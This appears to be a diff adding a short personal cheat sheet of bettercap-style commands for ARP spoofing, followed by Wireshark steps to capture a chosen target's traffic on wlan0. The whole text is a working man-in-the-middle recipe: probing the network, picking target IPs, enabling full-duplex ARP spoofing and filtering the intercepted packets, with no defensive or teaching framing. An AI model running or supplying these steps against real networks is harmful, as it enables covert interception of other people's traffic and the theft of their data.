@@ -1,0 +1,11 @@
+Net.probe on
+net.show
+Set arp.spoof.fullduplex true
+Set arp.spoof.targets (IP from netshow)
+
+Open Wireshark
+Open wlan0
+Type in search
+ip.src == (ip address from net show)
+
+Arp.spoof on
